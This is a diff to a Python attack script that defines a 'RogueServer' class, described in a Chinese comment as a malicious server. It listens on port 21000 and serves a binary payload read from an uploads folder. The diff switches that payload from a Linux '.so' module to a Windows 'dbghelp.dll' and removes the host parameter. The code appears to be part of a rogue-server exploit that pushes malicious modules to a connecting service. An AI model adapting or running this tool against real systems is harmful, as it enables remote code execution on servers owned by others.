@@ -38,8 +38,7 @@ def dout(sock, msg, silent=False):
             print("\033[1;32;40m[<-]\033[0m {}......{}".format(msg[:80], msg[-80:]))
             
 class RogueServer:
-    def __init__(self, lhost, lport, payload, silent=False):
-        self._host = lhost
+    def __init__(self, lport, payload, silent=False):
         self._port = lport
         self._payload = payload
         self._silent = silent
@@ -77,7 +76,7 @@ class RogueServer:
 
     def start(self):
         """启动恶意服务器"""
-        print("[*] Starting rogue server on {}:{}".format(self._host, self._port))
+        print("[*] Starting rogue server on port {}".format(self._port))
         try:
             cli, addr = self._sock.accept()
             print("\033[92m[+]\033[0m Accepted connection from {}:{}".format(addr[0], addr[1]))
@@ -101,9 +100,8 @@ class RogueServer:
         finally:
             self.close()
 
-lhost = "127.0.0.1"
 lport = 21000
-payload = open("uploads/module.so", "rb").read()
+payload = open("uploads/dbghelp.dll", "rb").read()
 
-rogue_server = RogueServer(lhost, lport, payload)
+rogue_server = RogueServer(lport, payload)
 rogue_server.start()
